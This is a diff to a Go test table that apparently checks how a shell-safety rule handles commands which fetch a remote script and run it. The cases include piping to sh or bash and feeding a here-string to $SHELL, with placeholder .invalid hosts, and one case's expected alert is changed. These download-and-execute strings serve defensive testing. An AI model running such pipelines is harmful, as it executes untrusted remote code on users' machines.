@@ -24,10 +24,9 @@ func TestGAP2198DisabledFetchedScriptRuleAcrossRoutes(t *testing.T) {
 		{"plain pipe", fetch + " -fsSL " + u + " | sh", false},
 		{"bash pipe", fetch + " " + u + " | bash", false},
 		{"tight pipe", fetch + " " + u + "|sh", false},
-		// Neither the pipeline reader nor the effects reader proves the
-		// pipeline when a command substitution follows it in the same call,
-		// so strict keeps its alert here, as before.
-		{"pipe and here string", fetch + " https://a.invalid/x | sh; \"$SHELL\" <<< \"$(" + fetch + " https://b.invalid/y)\"", true},
+		// The first pipeline executes the fetched script even though another
+		// fetch appears in a later here-string in the same call.
+		{"pipe and here string", fetch + " https://a.invalid/x | sh; \"$SHELL\" <<< \"$(" + fetch + " https://b.invalid/y)\"", false},
 		{"here string", "\"$SHELL\" <<< \"$(" + fetch + " " + u + ")\"", false},
 		{"printf to variable shell", "printf '%s\\n' \"$(" + fetch + " " + u + ")\" | \"$SHELL\"", false},
 		{"stdin script flags", fetch + " " + u + " | sh -s -- --flag", false},
